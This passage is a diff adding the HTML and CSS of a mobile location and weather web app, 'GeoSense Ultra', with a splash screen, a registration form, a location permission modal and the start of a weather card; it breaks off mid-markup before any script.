@@ -1,0 +1,1854 @@
+<!doctype html>
+<html lang="en"> 
+ <head> 
+  <meta charset="UTF-8"> 
+  <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no,viewport-fit=cover"> 
+  <meta name="apple-mobile-web-app-capable" content="yes"> 
+  <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent"> 
+  <meta name="theme-color" content="#0a0e27"> 
+  <title>GeoSense Ultra — AI Location Intelligence</title> 
+  <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"> 
+  <link rel="preconnect" href="https://fonts.googleapis.com"> 
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800;900&amp;display=swap" rel="stylesheet"> 
+  <style>
+:root{
+--primary:#4f46e5;--primary-light:#818cf8;--primary-dark:#3730a3;
+--accent:#06d6a0;--accent-glow:0 0 20px rgba(6,214,160,.4);
+--neon-cyan:#22d3ee;--neon-violet:#a78bfa;--neon-pink:#f472b6;
+--bg-dark:#0a0e27;--bg-card:rgba(15,20,50,.65);--bg-glass:rgba(255,255,255,.06);
+--text-primary:#f1f5f9;--text-secondary:#94a3b8;--text-muted:#64748b;
+--border-glass:rgba(255,255,255,.08);--shadow-glow:0 8px 32px rgba(79,70,229,.18);
+--radius-sm:12px;--radius-md:20px;--radius-lg:28px;--radius-xl:36px;
+--safe-top:env(safe-area-inset-top,0px);--safe-bottom:env(safe-area-inset-bottom,0px);
+--safe-left:env(safe-area-inset-left,0px);--safe-right:env(safe-area-inset-right,0px);
+--mood-color:var(--primary);--mood-glow:var(--shadow-glow);
+}
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+html{font-size:16px;-webkit-text-size-adjust:100%;scroll-behavior:smooth}
+body{font-family:'Inter',system-ui,-apple-system,sans-serif;background:var(--bg-dark);color:var(--text-primary);overflow-x:hidden;-webkit-font-smoothing:antialiased;-moz-osx-font-smoothing:grayscale;overscroll-behavior:none;min-height:100vh;min-height:100dvh}
+input,button,select,textarea{font-family:inherit;font-size:inherit}
+button{cursor:pointer;border:none;background:none;-webkit-tap-highlight-color:transparent}
+a{text-decoration:none;color:inherit}
+
+/* ============== SPLASH SCREEN ============== */
+#splashScreen{position:fixed;inset:0;z-index:10000;background:var(--bg-dark);display:flex;flex-direction:column;align-items:center;justify-content:center;transition:opacity .8s,transform .8s}
+#splashScreen.hidden{opacity:0;transform:scale(1.05);pointer-events:none}
+.splash-logo{width:120px;height:120px;position:relative;margin-bottom:32px}
+.splash-logo svg{width:100%;height:100%;filter:drop-shadow(0 0 30px rgba(79,70,229,.6))}
+.splash-ring{position:absolute;inset:-20px;border:2px solid transparent;border-top-color:var(--neon-cyan);border-radius:50%;animation:splashSpin 1.5s linear infinite}
+.splash-ring:nth-child(2){inset:-35px;border-top-color:var(--neon-violet);animation-duration:2s;animation-direction:reverse}
+@keyframes splashSpin{to{transform:rotate(360deg)}}
+.splash-title{font-size:28px;font-weight:800;background:linear-gradient(135deg,#818cf8,#22d3ee,#a78bfa);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;margin-bottom:8px;letter-spacing:-.5px}
+.splash-sub{color:var(--text-muted);font-size:13px;font-weight:500;letter-spacing:2px;text-transform:uppercase;margin-bottom:48px}
+.splash-progress{width:200px;height:3px;background:rgba(255,255,255,.08);border-radius:4px;overflow:hidden}
+.splash-bar{height:100%;width:0%;background:linear-gradient(90deg,var(--primary),var(--neon-cyan));border-radius:4px;transition:width .4s ease}
+.splash-step{color:var(--text-muted);font-size:12px;margin-top:16px;min-height:18px;transition:opacity .3s}
+
+/* ============== PARTICLES CANVAS ============== */
+#particlesCanvas{position:fixed;inset:0;z-index:0;pointer-events:none;opacity:.5}
+
+/* ============== WEATHER EFFECTS OVERLAY ============== */
+#weatherEffects{position:fixed;inset:0;z-index:1;pointer-events:none;overflow:hidden}
+.rain-drop{position:absolute;width:2px;background:linear-gradient(transparent,rgba(100,180,255,.6));border-radius:0 0 2px 2px;animation:rainFall linear infinite}
+@keyframes rainFall{0%{transform:translateY(-100vh) translateX(0)}100%{transform:translateY(100vh) translateX(-20px)}}
+.snow-flake{position:absolute;width:6px;height:6px;background:rgba(255,255,255,.8);border-radius:50%;animation:snowFall linear infinite}
+@keyframes snowFall{0%{transform:translateY(-10vh) rotate(0deg)}100%{transform:translateY(110vh) rotate(360deg)}}
+.star{position:absolute;width:2px;height:2px;background:#fff;border-radius:50%;animation:twinkle 3s ease-in-out infinite}
+@keyframes twinkle{0%,100%{opacity:.2;transform:scale(1)}50%{opacity:1;transform:scale(1.5)}}
+.sun-glow{position:absolute;top:-80px;right:-80px;width:250px;height:250px;background:radial-gradient(circle,rgba(255,200,50,.3),transparent 70%);border-radius:50%;animation:sunPulse 4s ease-in-out infinite}
+@keyframes sunPulse{0%,100%{transform:scale(1);opacity:.6}50%{transform:scale(1.15);opacity:.9}}
+.moon-glow{position:absolute;top:30px;right:40px;width:80px;height:80px;background:radial-gradient(circle,rgba(200,210,255,.25),transparent 70%);border-radius:50%;animation:moonPulse 5s ease-in-out infinite}
+@keyframes moonPulse{0%,100%{opacity:.5}50%{opacity:.9}}
+.heat-shimmer{position:absolute;inset:0;background:linear-gradient(transparent 40%,rgba(255,100,0,.03) 50%,transparent 60%);animation:heatWave 2s ease-in-out infinite}
+@keyframes heatWave{0%,100%{transform:translateY(0) scaleY(1)}50%{transform:translateY(-5px) scaleY(1.02)}}
+.frost-overlay{position:absolute;inset:0;background:radial-gradient(ellipse at top,rgba(180,220,255,.08),transparent 60%);pointer-events:none}
+
+/* ============== MOOD BACKGROUNDS ============== */
+.mood-bg{position:fixed;inset:0;z-index:0;transition:opacity 1s ease;opacity:0;pointer-events:none}
+.mood-bg.active{opacity:1}
+.mood-bg-happy{background:radial-gradient(ellipse at 30% 20%,rgba(255,200,50,.08),transparent 60%),radial-gradient(ellipse at 70% 80%,rgba(255,120,50,.06),transparent 50%)}
+.mood-bg-sad{background:radial-gradient(ellipse at 50% 30%,rgba(59,130,246,.1),transparent 60%),radial-gradient(ellipse at 30% 80%,rgba(100,116,139,.08),transparent 50%)}
+.mood-bg-calm{background:radial-gradient(ellipse at 40% 40%,rgba(6,214,160,.06),transparent 60%),radial-gradient(ellipse at 70% 70%,rgba(79,70,229,.05),transparent 50%)}
+.mood-bg-energetic{background:radial-gradient(ellipse at 60% 20%,rgba(249,115,22,.08),transparent 50%),radial-gradient(ellipse at 20% 70%,rgba(234,88,12,.06),transparent 50%)}
+.mood-bg-romantic{background:radial-gradient(ellipse at 50% 50%,rgba(244,114,182,.08),transparent 60%),radial-gradient(ellipse at 30% 30%,rgba(236,72,153,.05),transparent 40%)}
+
+/* ============== CONFETTI / MOOD PARTICLES ============== */
+#moodParticles{position:fixed;inset:0;z-index:1;pointer-events:none;overflow:hidden}
+.confetti{position:absolute;width:8px;height:8px;border-radius:2px;animation:confettiFall linear infinite}
+@keyframes confettiFall{0%{transform:translateY(-10vh) rotate(0deg) scale(1);opacity:1}100%{transform:translateY(110vh) rotate(720deg) scale(.3);opacity:0}}
+.heart-particle{position:absolute;color:rgba(244,114,182,.5);font-size:14px;animation:heartFloat 6s ease-in-out infinite}
+@keyframes heartFloat{0%{transform:translateY(100vh) scale(.5);opacity:0}20%{opacity:.7}80%{opacity:.5}100%{transform:translateY(-10vh) scale(1);opacity:0}}
+
+/* ============== REGISTRATION SCREEN ============== */
+#regScreen{position:fixed;inset:0;z-index:9000;background:var(--bg-dark);display:flex;flex-direction:column;align-items:center;justify-content:center;padding:24px;transition:opacity .6s,transform .6s}
+#regScreen.hidden{opacity:0;transform:translateY(30px);pointer-events:none}
+.reg-container{width:100%;max-width:380px;text-align:center}
+.reg-logo{width:80px;height:80px;margin:0 auto 24px}
+.reg-logo svg{width:100%;height:100%;filter:drop-shadow(0 0 20px rgba(79,70,229,.5))}
+.reg-title{font-size:26px;font-weight:800;margin-bottom:4px;background:linear-gradient(135deg,#818cf8,#22d3ee);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.reg-subtitle{color:var(--text-muted);font-size:13px;margin-bottom:36px}
+.input-group{margin-bottom:20px;text-align:left}
+.input-group label{display:block;font-size:12px;font-weight:600;color:var(--text-secondary);margin-bottom:8px;letter-spacing:.5px;text-transform:uppercase}
+.input-group input{width:100%;padding:14px 18px;background:var(--bg-glass);border:1px solid var(--border-glass);border-radius:var(--radius-sm);color:var(--text-primary);font-size:16px;font-weight:500;transition:border-color .3s,box-shadow .3s;outline:none;-webkit-appearance:none}
+.input-group input:focus{border-color:var(--primary-light);box-shadow:0 0 0 3px rgba(129,140,248,.15)}
+.input-group input::placeholder{color:var(--text-muted)}
+.btn-primary{width:100%;padding:16px;background:linear-gradient(135deg,var(--primary),var(--primary-light));color:#fff;font-size:16px;font-weight:700;border-radius:var(--radius-sm);border:none;position:relative;overflow:hidden;transition:transform .2s,box-shadow .3s;margin-top:8px}
+.btn-primary:active{transform:scale(.97)}
+.btn-primary:disabled{opacity:.5;pointer-events:none}
+.btn-primary .ripple{position:absolute;border-radius:50%;background:rgba(255,255,255,.3);transform:scale(0);animation:rippleAnim .6s ease-out}
+@keyframes rippleAnim{to{transform:scale(4);opacity:0}}
+.reg-footer{margin-top:24px;color:var(--text-muted);font-size:11px}
+
+/* ============== GPS PERMISSION MODAL ============== */
+#gpsModal{position:fixed;inset:0;z-index:9500;background:rgba(0,0,0,.7);backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px);display:none;align-items:center;justify-content:center;padding:24px}
+#gpsModal.show{display:flex}
+.gps-modal-content{background:linear-gradient(145deg,rgba(15,20,55,.95),rgba(10,14,39,.98));border:1px solid var(--border-glass);border-radius:var(--radius-lg);padding:40px 28px;max-width:360px;width:100%;text-align:center;animation:modalEnter .5s ease}
+@keyframes modalEnter{from{opacity:0;transform:translateY(30px) scale(.95)}to{opacity:1;transform:translateY(0) scale(1)}}
+.gps-icon{width:80px;height:80px;margin:0 auto 20px;background:linear-gradient(135deg,var(--primary),var(--neon-cyan));border-radius:50%;display:flex;align-items:center;justify-content:center;animation:gpsPulse 2s ease-in-out infinite}
+@keyframes gpsPulse{0%,100%{box-shadow:0 0 0 0 rgba(79,70,229,.4)}50%{box-shadow:0 0 0 20px rgba(79,70,229,0)}}
+.gps-icon svg{width:40px;height:40px;fill:#fff}
+.gps-modal-title{font-size:20px;font-weight:700;margin-bottom:8px}
+.gps-modal-text{color:var(--text-secondary);font-size:14px;line-height:1.6;margin-bottom:24px}
+.gps-safari-hint{background:rgba(255,200,50,.08);border:1px solid rgba(255,200,50,.15);border-radius:var(--radius-sm);padding:12px;margin-bottom:20px;font-size:12px;color:rgba(255,200,50,.9);line-height:1.5;display:none}
+.is-safari .gps-safari-hint{display:block}
+.gps-status{font-size:13px;color:var(--text-muted);min-height:20px;margin-top:12px}
+.gps-status.error{color:#ef4444}
+.gps-status.success{color:var(--accent)}
+.gps-retry{display:none;margin-top:12px;padding:10px 24px;background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.12);border-radius:var(--radius-sm);color:var(--text-primary);font-size:14px;font-weight:600}
+
+/* ============== MAIN APP CONTAINER ============== */
+#appContainer{display:none;position:relative;min-height:100vh;min-height:100dvh;padding-bottom:calc(80px + var(--safe-bottom))}
+#appContainer.show{display:block}
+.page{display:none;padding:calc(20px + var(--safe-top)) 16px 20px;min-height:calc(100vh - 80px);min-height:calc(100dvh - 80px);animation:pageEnter .4s ease}
+.page.active{display:block}
+@keyframes pageEnter{from{opacity:0;transform:translateY(12px)}to{opacity:1;transform:translateY(0)}}
+
+/* ============== HEADER ============== */
+.app-header{display:flex;align-items:center;justify-content:space-between;margin-bottom:20px;padding:0 4px}
+.header-left{display:flex;align-items:center;gap:10px}
+.header-avatar{width:40px;height:40px;border-radius:50%;background:linear-gradient(135deg,var(--primary),var(--neon-cyan));display:flex;align-items:center;justify-content:center;font-weight:700;font-size:16px;color:#fff;flex-shrink:0}
+.header-greeting{font-size:13px;color:var(--text-secondary)}
+.header-name{font-size:17px;font-weight:700}
+.header-right{display:flex;align-items:center;gap:8px}
+.header-time{font-size:12px;color:var(--text-muted);font-weight:500}
+.header-dot{width:8px;height:8px;border-radius:50%;background:var(--accent);animation:dotPulse 2s infinite}
+@keyframes dotPulse{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.5;transform:scale(.8)}}
+
+/* ============== WEATHER CARD ============== */
+.weather-card{background:var(--bg-card);backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);border:1px solid var(--border-glass);border-radius:var(--radius-lg);padding:24px;margin-bottom:16px;position:relative;overflow:hidden}
+.weather-card::before{content:'';position:absolute;top:0;left:0;right:0;height:2px;background:linear-gradient(90deg,transparent,var(--mood-color),transparent)}
+.weather-main{display:flex;align-items:center;justify-content:space-between;margin-bottom:16px}
+.weather-temp-wrap{display:flex;align-items:flex-start;gap:4px}
+.weather-temp{font-size:56px;font-weight:800;line-height:1;letter-spacing:-2px}
+.weather-unit{font-size:18px;font-weight:600;color:var(--text-secondary);margin-top:8px}
+.weather-info{text-align:right}
+.weather-condition{font-size:15px;font-weight:600;margin-bottom:4px}
+.weather-location{font-size:12px;color:var(--text-muted)}
+.weather-icon-big{font-size:48px;margin-bottom:4px;text-align:right}
+.weather-details{display:grid;grid-template-columns:repeat(3,1fr);gap:8px}
+.weather-detail{background:var(--bg-glass);border-radius:var(--radius-sm);padding:12px 8px;text-align:center}
+.weather-detail-icon{font-size:18px;margin-bottom:4px}
+.weather-detail-val{font-size:15px;font-weight:700}
+.weather-detail-label{font-size:10px;color:var(--text-muted);text-transform:uppercase;letter-spacing:.5px;margin-top:2px}
+.count-up{transition:all .6s ease}
+
+/* ============== MOOD SECTION ============== */
+.section-title{font-size:18px;font-weight:700;margin-bottom:14px;display:flex;align-items:center;gap:8px}
+.section-title .dot{width:6px;height:6px;border-radius:50%;background:var(--mood-color)}
+.mood-grid{display:grid;grid-template-columns:repeat(5,1fr);gap:10px;margin-bottom:20px}
+.mood-btn{background:var(--bg-glass);border:1px solid var(--border-glass);border-radius:var(--radius-md);padding:14px 6px;text-align:center;transition:all .4s ease;position:relative;overflow:hidden}
+.mood-btn.active{border-color:var(--mood-color);background:rgba(79,70,229,.12);box-shadow:0 0 20px rgba(79,70,229,.15)}
+.mood-btn:active{transform:scale(.93)}
+.mood-emoji{font-size:28px;display:block;margin-bottom:6px;transition:transform .3s}
+.mood-btn.active .mood-emoji{transform:scale(1.2)}
+.mood-label{font-size:10px;font-weight:600;color:var(--text-secondary);text-transform:uppercase;letter-spacing:.3px}
+
+/* ============== AI SUGGESTION CARD ============== */
+.suggestion-card{background:var(--bg-card);backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);border:1px solid var(--border-glass);border-radius:var(--radius-lg);padding:20px;margin-bottom:16px;animation:suggestionEnter .6s ease;position:relative;overflow:hidden}
+.suggestion-card::after{content:'';position:absolute;top:-50%;right:-50%;width:100%;height:100%;background:radial-gradient(circle,rgba(79,70,229,.06),transparent 70%);pointer-events:none}
+@keyframes suggestionEnter{from{opacity:0;transform:translateX(-20px)}to{opacity:1;transform:translateX(0)}}
+.suggestion-header{display:flex;align-items:center;gap:12px;margin-bottom:12px}
+.suggestion-icon{width:44px;height:44px;border-radius:14px;display:flex;align-items:center;justify-content:center;font-size:22px;flex-shrink:0}
+.suggestion-category{font-size:11px;font-weight:600;color:var(--neon-cyan);text-transform:uppercase;letter-spacing:.5px}
+.suggestion-name{font-size:16px;font-weight:700;margin-top:2px}
+.suggestion-body{display:flex;align-items:center;justify-content:space-between}
+.suggestion-reason{font-size:12px;color:var(--text-muted);line-height:1.5;max-width:70%}
+.suggestion-dist{font-size:12px;font-weight:600;color:var(--text-secondary);background:var(--bg-glass);padding:6px 12px;border-radius:20px}
+
+/* ============== NEARBY SECTION ============== */
+.nearby-scroll{display:flex;gap:12px;overflow-x:auto;padding-bottom:8px;-webkit-overflow-scrolling:touch;scrollbar-width:none}
+.nearby-scroll::-webkit-scrollbar{display:none}
+.nearby-card{flex:0 0 140px;background:var(--bg-card);backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);border:1px solid var(--border-glass);border-radius:var(--radius-md);padding:16px 12px;text-align:center;animation:nearbyEnter .5s ease backwards}
+@keyframes nearbyEnter{from{opacity:0;transform:translateY(15px) scale(.95)}to{opacity:1;transform:translateY(0) scale(1)}}
+.nearby-card-icon{font-size:30px;margin-bottom:8px}
+.nearby-card-name{font-size:13px;font-weight:600;margin-bottom:4px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.nearby-card-dist{font-size:11px;color:var(--text-muted)}
+.nearby-card-type{font-size:9px;color:var(--neon-cyan);font-weight:600;text-transform:uppercase;letter-spacing:.5px;margin-top:4px}
+.nearby-summary{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-top:14px}
+.nearby-stat{background:var(--bg-glass);border-radius:var(--radius-sm);padding:12px 8px;text-align:center}
+.nearby-stat-icon{font-size:20px;margin-bottom:4px}
+.nearby-stat-count{font-size:20px;font-weight:800}
+.nearby-stat-label{font-size:9px;color:var(--text-muted);text-transform:uppercase;letter-spacing:.5px}
+
+/* ============== MOVEMENT SECTION ============== */
+.movement-card{background:var(--bg-card);backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);border:1px solid var(--border-glass);border-radius:var(--radius-lg);padding:20px;margin-bottom:16px}
+.movement-stats{display:grid;grid-template-columns:repeat(3,1fr);gap:8px}
+.movement-stat{text-align:center}
+.movement-stat-val{font-size:22px;font-weight:800;color:var(--neon-cyan)}
+.movement-stat-label{font-size:10px;color:var(--text-muted);text-transform:uppercase;letter-spacing:.5px;margin-top:2px}
+.movement-status{display:flex;align-items:center;justify-content:center;gap:8px;margin-top:14px;padding:10px;background:var(--bg-glass);border-radius:var(--radius-sm)}
+.movement-status-dot{width:8px;height:8px;border-radius:50%}
+.movement-status-dot.still{background:#94a3b8}
+.movement-status-dot.walking{background:var(--accent);animation:dotPulse 1.5s infinite}
+.movement-status-dot.running{background:#f59e0b;animation:dotPulse 1s infinite}
+.movement-status-dot.driving{background:#ef4444;animation:dotPulse .7s infinite}
+.movement-status-text{font-size:13px;font-weight:600}
+
+/* ============== MAP PAGE ============== */
+#mapContainer{width:100%;height:calc(100vh - 80px);height:calc(100dvh - 80px);border-radius:0;position:relative}
+.map-page{padding:0 !important}
+.map-overlay{position:absolute;top:calc(12px + var(--safe-top));left:12px;right:12px;z-index:1000;display:flex;justify-content:space-between;pointer-events:none}
+.map-overlay>*{pointer-events:auto}
+.map-info-badge{background:rgba(10,14,39,.85);backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px);border:1px solid var(--border-glass);border-radius:var(--radius-sm);padding:10px 14px;font-size:12px;font-weight:600}
+.map-btn{width:44px;height:44px;background:rgba(10,14,39,.85);backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px);border:1px solid var(--border-glass);border-radius:50%;display:flex;align-items:center;justify-content:center;color:#fff;font-size:18px}
+.map-btn:active{transform:scale(.9)}
+.map-bottom-bar{position:absolute;bottom:calc(90px + var(--safe-bottom));left:12px;right:12px;z-index:1000;background:rgba(10,14,39,.85);backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px);border:1px solid var(--border-glass);border-radius:var(--radius-md);padding:14px 18px;display:flex;align-items:center;justify-content:space-between}
+.map-stat{text-align:center}
+.map-stat-val{font-size:16px;font-weight:700}
+.map-stat-label{font-size:9px;color:var(--text-muted);text-transform:uppercase}
+
+/* ============== PROFILE PAGE ============== */
+.profile-header{text-align:center;padding:20px 0 30px}
+.profile-avatar-lg{width:90px;height:90px;border-radius:50%;background:linear-gradient(135deg,var(--primary),var(--neon-cyan));display:flex;align-items:center;justify-content:center;font-size:34px;font-weight:800;color:#fff;margin:0 auto 16px;box-shadow:0 0 30px rgba(79,70,229,.3)}
+.profile-name{font-size:22px;font-weight:800}
+.profile-username{font-size:14px;color:var(--text-muted);margin-top:2px}
+.profile-stats{display:flex;justify-content:center;gap:32px;margin-top:20px}
+.profile-stat-num{font-size:20px;font-weight:800}
+.profile-stat-label{font-size:11px;color:var(--text-muted)}
+.profile-section{background:var(--bg-card);backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);border:1px solid var(--border-glass);border-radius:var(--radius-lg);padding:20px;margin-bottom:14px}
+.profile-section-title{font-size:14px;font-weight:700;margin-bottom:14px;color:var(--text-secondary)}
+.profile-row{display:flex;align-items:center;justify-content:space-between;padding:12px 0;border-bottom:1px solid var(--border-glass)}
+.profile-row:last-child{border-bottom:none}
+.profile-row-label{font-size:13px;color:var(--text-muted)}
+.profile-row-value{font-size:13px;font-weight:600}
+
+/* ============== BOTTOM NAV ============== */
+.bottom-nav{position:fixed;bottom:0;left:0;right:0;z-index:5000;background:rgba(10,14,39,.92);backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);border-top:1px solid var(--border-glass);padding:8px 0 calc(8px + var(--safe-bottom));display:flex;justify-content:space-around;align-items:center}
+.nav-btn{display:flex;flex-direction:column;align-items:center;gap:4px;padding:8px 16px;border-radius:16px;transition:all .3s;position:relative}
+.nav-btn.active{background:rgba(79,70,229,.12)}
+.nav-btn.active .nav-icon{color:var(--primary-light)}
+.nav-btn.active .nav-label{color:var(--primary-light)}
+.nav-icon{width:24px;height:24px;color:var(--text-muted);transition:color .3s}
+.nav-label{font-size:10px;font-weight:600;color:var(--text-muted);transition:color .3s}
+
+/* ============== TOAST ============== */
+.toast{position:fixed;top:calc(20px + var(--safe-top));left:50%;transform:translateX(-50%) translateY(-100px);z-index:20000;background:rgba(15,20,50,.95);backdrop-filter:blur(16px);-webkit-backdrop-filter:blur(16px);border:1px solid var(--border-glass);border-radius:var(--radius-sm);padding:14px 24px;font-size:13px;font-weight:600;transition:transform .4s ease;white-space:nowrap;max-width:90vw;overflow:hidden;text-overflow:ellipsis}
+.toast.show{transform:translateX(-50%) translateY(0)}
+.toast.success{border-color:rgba(6,214,160,.3);color:var(--accent)}
+.toast.error{border-color:rgba(239,68,68,.3);color:#ef4444}
+.toast.info{border-color:rgba(79,70,229,.3);color:var(--primary-light)}
+
+/* ============== CUSTOM MAP MARKERS ============== */
+.user-marker{width:24px;height:24px;position:relative}
+.user-marker-dot{width:24px;height:24px;background:var(--primary);border:3px solid #fff;border-radius:50%;position:relative;z-index:2;box-shadow:0 2px 8px rgba(79,70,229,.5)}
+.user-marker-ring{position:absolute;inset:-12px;border:2px solid rgba(79,70,229,.3);border-radius:50%;animation:markerPulse 2s ease-out infinite}
+@keyframes markerPulse{0%{transform:scale(.6);opacity:1}100%{transform:scale(2);opacity:0}}
+.user-marker-ring2{position:absolute;inset:-12px;border:2px solid rgba(79,70,229,.15);border-radius:50%;animation:markerPulse 2s ease-out infinite .7s}
+.poi-marker{width:32px;height:32px;border-radius:10px;display:flex;align-items:center;justify-content:center;font-size:16px;box-shadow:0 4px 12px rgba(0,0,0,.3);border:2px solid rgba(255,255,255,.2)}
+.poi-cafe{background:#c0392b}
+.poi-restaurant{background:#e67e22}
+.poi-park{background:#27ae60}
+.poi-shop{background:#8e44ad}
+.poi-default{background:#34495e}
+
+/* ============== LEAFLET OVERRIDES ============== */
+.leaflet-container{background:#0a0e27;font-family:'Inter',sans-serif}
+.leaflet-control-zoom{border:none !important;box-shadow:none !important}
+.leaflet-control-zoom a{background:rgba(10,14,39,.85) !important;backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px);color:#fff !important;border:1px solid var(--border-glass) !important;width:40px !important;height:40px !important;line-height:40px !important;font-size:18px !important;border-radius:12px !important;margin-bottom:4px !important}
+.leaflet-control-attribution{display:none !important}
+
+/* ============== ANIMATIONS ============== */
+@keyframes fadeIn{from{opacity:0}to{opacity:1}}
+@keyframes slideUp{from{opacity:0;transform:translateY(20px)}to{opacity:1;transform:translateY(0)}}
+.anim-fade{animation:fadeIn .5s ease}
+.anim-slide-up{animation:slideUp .5s ease}
+</style> 
+ </head> 
+ <body> <!-- ============ SPLASH SCREEN ============ --> 
+  <div id="splashScreen"> 
+   <canvas id="particlesSplash" style="position:absolute;inset:0;z-index:0"></canvas> 
+   <div style="position:relative;z-index:1;display:flex;flex-direction:column;align-items:center"> 
+    <div class="splash-logo"> 
+     <div class="splash-ring"></div> 
+     <div class="splash-ring"></div> 
+     <svg viewbox="0 0 100 100" fill="none"> <defs> 
+       <lineargradient id="logoGrad" x1="0" y1="0" x2="100" y2="100"> 
+        <stop offset="0%" stop-color="#818cf8" /> 
+        <stop offset="50%" stop-color="#22d3ee" /> 
+        <stop offset="100%" stop-color="#a78bfa" /> 
+       </lineargradient> 
+      </defs> <circle cx="50" cy="50" r="35" stroke="url(#logoGrad)" stroke-width="3" fill="none" /> <circle cx="50" cy="50" r="6" fill="url(#logoGrad)" /> <circle cx="50" cy="50" r="18" stroke="url(#logoGrad)" stroke-width="1.5" fill="none" stroke-dasharray="4 4" /> <path d="M50 15 L50 25 M50 75 L50 85 M15 50 L25 50 M75 50 L85 50" stroke="url(#logoGrad)" stroke-width="2" stroke-linecap="round" /> 
+     </svg> 
+    </div> 
+    <div class="splash-title">
+     GeoSense Ultra
+    </div> 
+    <div class="splash-sub">
+     AI Location Intelligence
+    </div> 
+    <div class="splash-progress">
+     <div class="splash-bar" id="splashBar"></div>
+    </div> 
+    <div class="splash-step" id="splashStep"></div> 
+   </div> 
+  </div> <!-- ============ REGISTRATION SCREEN ============ --> 
+  <div id="regScreen" class="hidden" style="display:none"> 
+   <div class="reg-container"> 
+    <div class="reg-logo"> 
+     <svg viewbox="0 0 100 100" fill="none"> <defs>
+       <lineargradient id="logoGrad2" x1="0" y1="0" x2="100" y2="100">
+        <stop offset="0%" stop-color="#818cf8" />
+        <stop offset="50%" stop-color="#22d3ee" />
+        <stop offset="100%" stop-color="#a78bfa" />
+       </lineargradient>
+      </defs> <circle cx="50" cy="50" r="35" stroke="url(#logoGrad2)" stroke-width="3" fill="none" /> <circle cx="50" cy="50" r="6" fill="url(#logoGrad2)" /> <circle cx="50" cy="50" r="18" stroke="url(#logoGrad2)" stroke-width="1.5" fill="none" stroke-dasharray="4 4" /> <path d="M50 15L50 25M50 75L50 85M15 50L25 50M75 50L85 50" stroke="url(#logoGrad2)" stroke-width="2" stroke-linecap="round" /> 
+     </svg> 
+    </div> 
+    <div class="reg-title">
+     Welcome
+    </div> 
+    <div class="reg-subtitle">
+     Create your GeoSense Ultra profile
+    </div> 
+    <div class="input-group"> <label>Full Name</label> 
+     <input type="text" id="regName" placeholder="Enter your name" autocomplete="name"> 
+    </div> 
+    <div class="input-group"> <label>Username</label> 
+     <input type="text" id="regUsername" placeholder="Choose a username" autocomplete="username"> 
+    </div> <button class="btn-primary" id="regBtn" onclick="handleRegister(event)"> Continue </button> 
+    <div class="reg-footer">
+     By continuing you agree to GeoSense Ultra Terms of Service
+    </div> 
+   </div> 
+  </div> <!-- ============ GPS PERMISSION MODAL ============ --> 
+  <div id="gpsModal"> 
+   <div class="gps-modal-content"> 
+    <div class="gps-icon"> 
+     <svg viewbox="0 0 24 24">
+      <path d="M12 2C8.13 2 5 5.13 5 9c0 5.25 7 13 7 13s7-7.75 7-13c0-3.87-3.13-7-7-7zm0 9.5c-1.38 0-2.5-1.12-2.5-2.5s1.12-2.5 2.5-2.5 2.5 1.12 2.5 2.5-1.12 2.5-2.5 2.5z" />
+     </svg> 
+    </div> 
+    <div class="gps-modal-title">
+     Enable Location
+    </div> 
+    <div class="gps-modal-text">
+     GeoSense Ultra needs your location to provide weather, nearby places, and AI suggestions tailored to where you are.
+    </div> 
+    <div class="gps-safari-hint"> <strong>Safari on iPhone:</strong> If no permission popup appears, go to Settings → Safari → Location and set to "Ask" or "Allow". Then reload this page. 
+    </div> <button class="btn-primary" id="gpsAllowBtn" onclick="requestGPS()">Allow Location Access</button> 
+    <div class="gps-status" id="gpsStatus"></div> <button class="gps-retry" id="gpsRetryBtn" onclick="requestGPS()">Try Again</button> 
+   </div> 
+  </div> <!-- ============ WEATHER EFFECTS ============ --> 
+  <div id="weatherEffects"></div> <!-- ============ MOOD BACKGROUNDS ============ --> 
+  <div class="mood-bg mood-bg-calm active" id="moodBgCalm"></div> 
+  <div class="mood-bg mood-bg-happy" id="moodBgHappy"></div> 
+  <div class="mood-bg mood-bg-sad" id="moodBgSad"></div> 
+  <div class="mood-bg mood-bg-energetic" id="moodBgEnergetic"></div> 
+  <div class="mood-bg mood-bg-romantic" id="moodBgRomantic"></div> 
+  <div id="moodParticles"></div> <!-- ============ PARTICLES CANVAS ============ --> 
+  <canvas id="particlesCanvas"></canvas> <!-- ============ MAIN APP ============ --> 
+  <div id="appContainer"> <!-- HOME PAGE --> 
+   <div class="page active" id="homePage"> 
+    <div class="app-header"> 
+     <div class="header-left"> 
+      <div class="header-avatar" id="headerAvatar">
+       G
+      </div> 
+      <div> 
+       <div class="header-greeting" id="headerGreeting">
+        Good Morning
+       </div> 
+       <div class="header-name" id="headerName">
+        Guest
+       </div> 
+      </div> 
+     </div> 
+     <div class="header-right"> 
+      <div class="header-time" id="headerTime">
+       --:--
+      </div> 
+      <div class="header-dot"></div> 
+     </div> 
+    </div> <!-- Weather Card --> 
+    <div class="weather-card" id="weatherCard"> 
+     <div class="weather-main"> 
+      <div> 
+       <div class="weather-temp-wrap"> 
+        <div class="weather-temp" id="weatherTemp">
+         --
+        </div> 
+        <div class="weather-unit">
+         °C
+        </div> 
+       </div> 
+       <div class="weather-condition" id="weatherCondition">
+        Loading...
+       </div> 
+       <div class="weather-location" id="weatherLocation">
+        Detecting location...
+       </div> 
+      </div> 
